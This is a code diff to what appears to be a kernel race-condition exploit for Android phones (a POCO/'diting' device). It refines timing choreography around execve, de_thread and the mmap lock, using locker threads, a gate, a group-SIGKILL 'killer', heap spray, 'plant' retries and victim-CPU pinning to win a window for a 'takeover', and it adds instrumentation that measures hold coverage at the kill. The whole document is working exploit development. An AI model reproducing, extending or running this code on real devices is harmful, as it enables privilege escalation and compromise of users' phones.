@@ -281,6 +281,11 @@ static int g_wake_cpu = -1;
  * HONOR Image.  The count shrinks on mmap failure because the tool cannot
  * read vm.max_map_count (denied to its uid). */
 #define GATE_VMAS_DEFAULT 50000u
+/* The killable ordered release's first hold must cover the exec's arm->execve
+ * path, so its default is the 60,000 bound; the measured margins are in
+ * external/port/timer-killable-order-2026-12-12/README.md.  core_state keeps
+ * 50,000, the value its device gate used. */
+#define KILLABLE_GATE_VMAS 60000u
 #define GATE_VMAS_FLOOR 4000u
 static unsigned g_gate_vmas = GATE_VMAS_DEFAULT;
 static unsigned g_gate_vmas_used;
@@ -296,9 +301,24 @@ struct plant_stage
                                       * started; both: 4 entering execve,
                                       * 5 execve returned */
     _Atomic unsigned long long t_crash_flag, t_crash_fault;
-    /* The killable killer: the group-SIGKILL dispatch and its result. */
-    _Atomic unsigned long long t_kill;
+    /* The killable killer: the old exec tid's vanish (the ESRCH observation)
+     * and the group-SIGKILL dispatch, plus its result.  tg->kill is the
+     * killer's own dispatch delay; t4->tg is the old leader's exit wait on
+     * the lockers (the exec's window), which the old kd conflated. */
+    _Atomic unsigned long long t_tid_gone, t_kill;
     _Atomic int kill_ret, kill_errno;
+    /* The killable lockers' last hold per slot.  `in` is stored before the
+     * mprotect (which takes the mmap write lock) and `out` after it; `n`
+     * counts the holds.  in > out means that hold was still in flight when
+     * the parent read the slot after the reap.  With t_kill this says
+     * whether any locker held the lock when the group SIGKILL went out, and
+     * the gap (kill - out) when one did not -- the hold-continuity question
+     * the old kd could not answer. */
+    struct
+    {
+        _Atomic unsigned long long in, out;
+        _Atomic unsigned n;
+    } hold[LOCKERS];
     _Atomic unsigned long long gate_hold_us;
     _Atomic unsigned gate_vmas;
     /* Ordered release (core_state, gate on): the second hold's timeline, the
@@ -312,6 +332,11 @@ struct plant_stage
     _Atomic unsigned long long t_leader_d; /* parent: old main thread 'D' */
     _Atomic unsigned long long t_leader_run; /* parent: old main thread left D */
     _Atomic unsigned long long t_leader_gone; /* parent: takeover comm seen */
+    /* Parent: the takeover's first 'D' after the pid exchange -- its
+     * mmap_read_lock_killable on the old mm waiting on the lock.  Absent within
+     * the observation window = the read was granted and the exec passed: the
+     * per-plant verdict the QEMU rwsem probe gives, readable on the device. */
+    _Atomic unsigned long long t_exec_d;
     _Atomic int h2_go;     /* parent -> gate: the leader was seen blocked */
     _Atomic int sched_err; /* ordered-release failure code (0 = none) */
     /* The exit-work lever's prep, done by the old main thread before the
@@ -347,8 +372,12 @@ static unsigned long long g_order_wait_b_ns = 2000000ull;  /* 2 ms */
  * delaying Z so the crash's write is queued before the takeover's read.  On
  * the diting's little cluster the close costs ~1 us/fd, so the default is
  * ~5.4 ms; the bound keeps base Z + D + B inside the gate's S0 hold. */
-static int g_exit_files = 6000;
+#define EXIT_FILES_DEFAULT 6000
+/* The killable lever's measured pad: it doubles the leader's post-read exit
+ * delay (50-95 ms on the POCO) while its second hold covers 0.37-1.18 s. */
+#define KILLABLE_EXIT_FILES 13000
 #define EXIT_FILES_MAX 13000
+static int g_exit_files = EXIT_FILES_DEFAULT;
 
 
 static unsigned long long now_ns(void)
@@ -1790,7 +1819,20 @@ static int locker_fn(void *x)
     }
     while (!atomic_load(&g_stop))
     {
+        unsigned hslot = slot % (unsigned)LOCKERS;
+        unsigned long long in = now_ns();
+
+        /* In-window stamp: a vDSO clock read and an atomic store, no
+         * syscall and no log (see struct plant_stage).  The stores bracket
+         * the mprotect that holds the mmap write lock. */
+        if (g_stage_page)
+            atomic_store(&g_stage_page->hold[hslot].in, in);
         syscall(SYS_mprotect, g_frag_base, g_frag_len, prot);
+        if (g_stage_page)
+        {
+            atomic_store(&g_stage_page->hold[hslot].out, now_ns());
+            atomic_fetch_add(&g_stage_page->hold[hslot].n, 1);
+        }
         prot = prot == PROT_NONE ? PROT_READ : PROT_NONE;
     }
     _exit(0);
@@ -1910,6 +1952,38 @@ static int killer_fn(void *x)
             sched_yield();
         }
     }
+    /*
+     * Ordered release: never kill blind.  The kill is released only after
+     * the second hold's request is stamped (the parent's 'D' arm); the arm
+     * precedes the tid vanish by construction, so a missing stamp means the
+     * observation failed and the plant must retry without the group kill.
+     * The bounded spin covers the slot-0 gate being scheduled late; 50 ms is
+     * far inside the first hold's remaining time and the plant's retry
+     * budget, and the normal case exits on the first read.
+     */
+    if (g_order)
+    {
+        unsigned long long deadline = now_ns() + 50000000ull;
+        int armed = 0;
+
+        while (g_stage_page && !atomic_load(&g_stage_page->t_h2_arm))
+        {
+            if (now_ns() > deadline)
+                break;
+            sched_yield();
+        }
+        if (g_stage_page && atomic_load(&g_stage_page->t_h2_arm))
+            armed = 1;
+        if (!armed)
+        {
+            logf("[-] killer: second hold not armed; no kill\n");
+            _exit(0);
+        }
+    }
+    /* The old exec tid vanished: from here to t_kill is the killer's own
+     * dispatch, not the old leader's exit wait. */
+    if (g_stage_page)
+        atomic_store(&g_stage_page->t_tid_gone, now_ns());
     if (g_stage_page)
         atomic_store(&g_stage_page->t_kill, now_ns());
     {
@@ -2098,6 +2172,19 @@ static void *exec_thread(void *x)
         stage_mark(3);
     for (volatile unsigned long i = 0; i < 5000000UL; i++)
         __asm__ volatile("" ::: "memory");
+    if (TRIGGER != TRIGGER_CORE_STATE && g_order)
+    {
+        /* Ordered release, killable P1: arm the gate's first hold and wait
+         * until its mprotect has begun.  The hold is what keeps the old
+         * leader's exit_mm read queued at de_thread; the parent's 'D'
+         * observation then requests the second hold (locker slot 0), behind
+         * which this thread's exec_mmap read queues. */
+        atomic_store(&g_gate_go, 1);
+        while (!atomic_load(&g_gate_in) && !atomic_load(&g_layout_err))
+            sched_yield();
+        if (atomic_load(&g_layout_err))
+            _exit(119);
+    }
     if (TRIGGER == TRIGGER_CORE_STATE)
     {
         if (g_order)
@@ -2213,6 +2300,8 @@ static void run_target(void)
     for (int i = 0; i < LOCKERS; i++)
         if (spawn_vm_helper(locker_fn) < 0)
             _exit(111);
+    if (g_gate_env && spawn_vm_helper(gate_fn) < 0)
+        _exit(115);
     if (TRIGGER == TRIGGER_CORE_STATE)
     {
         int c;
@@ -2222,8 +2311,6 @@ static void run_target(void)
         if (c < 0)
             _exit(113);
         atomic_store(&g_crasher_pid, c);
-        if (g_gate_env && spawn_vm_helper(gate_fn) < 0)
-            _exit(115);
         if (g_kill_dump)
         {
             int s = spawn_vm_helper(sentinel_fn);
@@ -2365,6 +2452,8 @@ static void *leader_observer(void *x)
     struct leader_obs *o = x;
     int T = o->target;
     int seen_d = 0, seen_run = 0, seen_gone = 0;
+    int seen_exec_d = 0;
+    unsigned long long exec_d_deadline = 0;
 
     while (!atomic_load(&g_obs_stop))
     {
@@ -2469,7 +2558,28 @@ static void *leader_observer(void *x)
                 }
             }
         }
-        if (seen_d && seen_run && seen_gone)
+        /*
+         * The takeover's killable read: after the pid exchange the tgid is
+         * the exec thread, so a 'D' here is exec_mmap's
+         * mmap_read_lock_killable waiting on the old mm's lock (the second
+         * hold).  TASK_KILLABLE masks to the TASK_REPORT 'D' letter.  The
+         * window is bounded: a granted read leaves no 'D' and the plant's
+         * class is the exec-succeeded one.
+         */
+        if (seen_gone && !seen_exec_d)
+        {
+            if (!exec_d_deadline)
+                exec_d_deadline = now_ns() + 200000000ull;
+            if (task_state(T) == 'D')
+            {
+                seen_exec_d = 1;
+                if (g_stage_page)
+                    atomic_store(&g_stage_page->t_exec_d, now_ns());
+            }
+            else if (now_ns() > exec_d_deadline)
+                seen_exec_d = 1; /* no read wait observed: granted */
+        }
+        if (seen_d && seen_run && seen_gone && seen_exec_d)
             break;
         usleep(200);
     }
@@ -3075,6 +3185,9 @@ static struct timer_tuning g_tuning =
     .leader_away = -1,
     .kill_dump = -1,
 };
+/* Set only when the tuning document supplies gate.vmas; otherwise the
+ * compiled per-trigger default applies. */
+static int g_tuning_gate_vmas_set;
 
 static int tune_u64(const struct gl_json_value *obj, const char *key,
                     unsigned long long *out)
@@ -3098,8 +3211,11 @@ static int tune_bool(const struct gl_json_value *obj, const char *key, int *out)
 static void tuning_apply(void)
 {
     if (g_tuning.gate >= 0)
-        g_gate_env = (g_tuning.gate != 0) && (TRIGGER == TRIGGER_CORE_STATE);
-    g_gate_vmas = g_tuning.gate_vmas;
+        g_gate_env = (g_tuning.gate != 0);
+    g_gate_vmas = g_tuning_gate_vmas_set
+                      ? g_tuning.gate_vmas
+                      : (TRIGGER == TRIGGER_KILLABLE ? KILLABLE_GATE_VMAS
+                                                    : GATE_VMAS_DEFAULT);
     g_gate_spin = g_tuning.gate_spin;
     g_crash_wait = g_tuning.crash_wait;
     g_stage_attempts = (int)g_tuning.stage_attempts;
@@ -3162,7 +3278,10 @@ static int tuning_load(const char *path)
         if (!tune_bool(o, "enabled", &b))
             g_tuning.gate = b;
         if (!tune_u64(o, "vmas", &v) && v >= 256 && v <= 60000)
+        {
             g_tuning.gate_vmas = (unsigned)v;
+            g_tuning_gate_vmas_set = 1;
+        }
         if (!tune_u64(o, "spin", &v) && v <= 100000000ull)
             g_tuning.gate_spin = (unsigned)v;
         if (!tune_u64(o, "crash_wait", &v))
@@ -3203,8 +3322,14 @@ static void plant_env_init(void)
     const char *e;
 
     /* Compiled trigger defaults, then the internal tuning document (loaded
-     * once at startup by tuning_load), then the diagnostic environment. */
-    g_gate_env = (TRIGGER == TRIGGER_CORE_STATE);
+     * once at startup by tuning_load), then the diagnostic environment.  The
+     * gate is on for both triggers: on core_state it is the rendezvous, on
+     * killable it is the ordered release's first hold. */
+    g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) ||
+                 (TRIGGER == TRIGGER_KILLABLE);
+    /* The exit-work lever's per-trigger default; the env below overrides. */
+    g_exit_files = (TRIGGER == TRIGGER_KILLABLE) ? KILLABLE_EXIT_FILES
+                                                 : EXIT_FILES_DEFAULT;
     g_spray_idle = (TRIGGER == TRIGGER_CORE_STATE);
     g_leader_away = (TRIGGER == TRIGGER_CORE_STATE);
     g_kill_dump = (TRIGGER == TRIGGER_CORE_STATE);
@@ -3220,12 +3345,11 @@ static void plant_env_init(void)
         g_spray_early = atoi(e);
     if ((e = getenv("TIMER_LOG_ON_VICTIM")))
         g_log_on_victim = atoi(e);
-    /* The mmap-lock gate is the default for the core_state trigger; the env
-     * is only an opt-out (TIMER_GATE=0, A/B and diagnostics).  It has no
-     * effect on the killable trigger, whose choreography never spawns the
-     * gate. */
+    /* The mmap-lock gate is the default for both triggers (on killable it is
+     * the ordered release's first hold); the env is only an opt-out
+     * (TIMER_GATE=0, A/B and diagnostics). */
     if ((e = getenv("TIMER_GATE")))
-        g_gate_env = (TRIGGER == TRIGGER_CORE_STATE) && atoi(e) != 0;
+        g_gate_env = atoi(e) != 0;
     if ((e = getenv("TIMER_GATE_SPIN")))
         g_gate_spin = strtoul(e, NULL, 10);
     if ((e = getenv("TIMER_GATE_WAIT")))
@@ -3271,6 +3395,20 @@ static void plant_env_init(void)
     }
     if ((e = getenv("TIMER_ORDER")))
         g_order_env = atoi(e) != 0;
+    /* The killable gate exists only for the ordered release: TIMER_ORDER=0
+     * is the old-shape control (no gate; the lockers alone). */
+    if (TRIGGER == TRIGGER_KILLABLE)
+    {
+        g_gate_env = g_gate_env && g_order_env;
+        /* The ordered path needs the victim for the exec thread: the leader
+         * (and, in the old shape, the lockers' contention) otherwise shares
+         * it, and a 40 ms scheduling gap after the arm can outrun the first
+         * hold (measured 2026-12-12: t4 131 ms vs h1 108 ms, the leader never
+         * seen blocked).  The away option pins the leader to a locker CPU,
+         * as the core_state ordered release does. */
+        if (g_gate_env)
+            g_leader_away = 1;
+    }
     if (g_stage_attempts < 1)
         g_stage_attempts = 1;
 }
@@ -3280,9 +3418,9 @@ static void plant_env_init(void)
 static void log_plant_stage(int tag, const char *when)
 {
     unsigned long long t1, t2, t3, t4, t5, cf, cx, tk, now;
-    unsigned long long th1, th2a, th2e, tld, trun, tlgo, h2h;
+    unsigned long long th1, th2a, th2e, tld, trun, tlgo, ted, h2h;
     long long r2, r3, r4, r5, rcf, rcx, rk, kd, kz;
-    long long rh1, rh2a, rh2e, rld, rrun, rlgo;
+    long long rh1, rh2a, rh2e, rld, rrun, rlgo, red;
     int krc, kerr;
 
     if (!g_stage_page)
@@ -3301,6 +3439,7 @@ static void log_plant_stage(int tag, const char *when)
     tld = atomic_load(&g_stage_page->t_leader_d);
     trun = atomic_load(&g_stage_page->t_leader_run);
     tlgo = atomic_load(&g_stage_page->t_leader_gone);
+    ted = atomic_load(&g_stage_page->t_exec_d);
     h2h = atomic_load(&g_stage_page->h2_hold_us);
     krc = atomic_load(&g_stage_page->kill_ret);
     kerr = atomic_load(&g_stage_page->kill_errno);
@@ -3320,6 +3459,7 @@ static void log_plant_stage(int tag, const char *when)
         rld = tld ? (long long)(tld - t1) / 1000 : -1;
         rrun = trun ? (long long)(trun - t1) / 1000 : -1;
         rlgo = tlgo ? (long long)(tlgo - t1) / 1000 : -1;
+        red = ted ? (long long)(ted - t1) / 1000 : -1;
         if (!t2) r2 = -1;
         if (!t3) r3 = -1;
         if (!t4) r4 = -1;
@@ -3342,6 +3482,7 @@ static void log_plant_stage(int tag, const char *when)
         rld = tld ? (long long)(tld / 1000) : -1;
         rrun = trun ? (long long)(trun / 1000) : -1;
         rlgo = tlgo ? (long long)(tlgo / 1000) : -1;
+        red = ted ? (long long)(ted / 1000) : -1;
     }
     /* kd: the killer's latency after the exec entered execve (us).
      * kz: the parent's observation time minus the kill (us): kill->zombie at
@@ -3364,17 +3505,60 @@ static void log_plant_stage(int tag, const char *when)
          "t1=%lld t2=%lld t3=%lld t4=%lld t5=%lld "
          "cf=%lld cx=%lld kill=%lld kd=%lld kz=%lld krc=%d kerr=%d "
          "h1=%lld h2a=%lld h2e=%lld h2h=%llu d=%lld run=%lld gone=%lld "
-         "serr=%u ord=%d files=%d un=%d us(%s)\n",
+         "ed=%lld serr=%u ord=%d files=%d un=%d us(%s)\n",
          tag, when, atomic_load(&g_stage_page->stage),
          atomic_load(&g_stage_page->err), atomic_load(&g_stage_page->timeout),
          atomic_load(&g_stage_page->gate_hold_us),
          atomic_load(&g_stage_page->gate_vmas),
          (long long)(t1 ? 0 : -1), r2, r3, r4, r5, rcf, rcx, rk, kd, kz,
-         krc, kerr, rh1, rh2a, rh2e, h2h, rld, rrun, rlgo,
+         krc, kerr, rh1, rh2a, rh2e, h2h, rld, rrun, rlgo, red,
          atomic_load(&g_stage_page->sched_err), g_order,
          atomic_load(&g_stage_page->prep_nfiles),
          atomic_load(&g_stage_page->prep_unshared),
          t1 ? "rel" : "abs");
+    /*
+     * The killable lockers' coverage at the kill.  L<i> is slot i's last
+     * hold: in/out (us, relative to t1) and the hold count; held=1 means the
+     * hold spanned t_kill; gap is t_kill - out when the last hold ended
+     * before the kill.  tg is the old tid's vanish and kg = t_kill - tg is
+     * the killer's own dispatch; t4 -> tg is the exec's window under the
+     * lockers.  The parent reads after the reap, so an in-flight hold shows
+     * as in > out.
+     */
+    {
+        char hb[256];
+        int off = 0;
+        unsigned long long ttg = atomic_load(&g_stage_page->t_tid_gone);
+        long long rtg = ttg ? ((t1 ? (long long)(ttg - t1) : (long long)ttg) /
+                               1000) : -1;
+        long long rkg = (ttg && tk) ? (long long)(tk - ttg) / 1000 : -1;
+
+        hb[0] = 0;
+        for (int i = 0; i < LOCKERS && off < (int)sizeof(hb); i++)
+        {
+            unsigned long long hi = atomic_load(&g_stage_page->hold[i].in);
+            unsigned long long ho = atomic_load(&g_stage_page->hold[i].out);
+            unsigned hn = atomic_load(&g_stage_page->hold[i].n);
+            long long rin = hi ? ((t1 ? (long long)(hi - t1) : (long long)hi) /
+                                  1000) : -1;
+            long long rout = ho ? ((t1 ? (long long)(ho - t1) : (long long)ho) /
+                                   1000) : -1;
+            int held = 0;
+            long long gap = -1;
+
+            if (hi && tk)
+            {
+                held = (hi <= tk) && (ho < hi || ho >= tk);
+                if (!held && ho && ho <= tk)
+                    gap = (long long)(tk - ho) / 1000;
+            }
+            off += snprintf(hb + off, sizeof(hb) - (size_t)off,
+                            "%sL%d=%lld/%lld/%u held=%d gap=%lld",
+                            i ? " " : "", i, rin, rout, hn, held, gap);
+        }
+        logf("[holds] plant%d %s tid_gone=%lld kg=%lld %s\n", tag, when, rtg,
+             rkg, hb);
+    }
 }
 
 static void run_plant(unsigned long long target, int tag, int mode,
@@ -3423,8 +3607,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     /* The ordered release needs the gate and one shared page (the gate's
      * second-hold handshake and the parent's observations).  Without either,
      * the old single-hold shape stays available as the diagnostic control. */
-    g_order = (TRIGGER == TRIGGER_CORE_STATE) && g_gate_env &&
-              g_stage_page != NULL && g_order_env;
+    g_order = g_gate_env && g_stage_page != NULL && g_order_env;
     logf("[+] ordered release: %s (B=%lluus exit_files=%d)\n",
          g_order ? "on (two holds)" : "off (single hold / no gate)",
          g_order_wait_b_ns / 1000ull, g_exit_files);
@@ -3791,7 +3974,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
         else
             logf("[!] plant%d leader observer failed; the gate will stay at "
                  "one hold\n", tag);
-        /* The exit-work lever must be in place before the release. */
+        /* The exit-work lever must be in place before the release.  On
+         * killable it widens exit_mm's read release -> the leader's exit, so
+         * the second hold's grant happens before the exec's read (a queued
+         * writer alone does not block the read's fast path; a *granted* one
+         * does). */
         {
             unsigned long long t0 = now_ns();
 
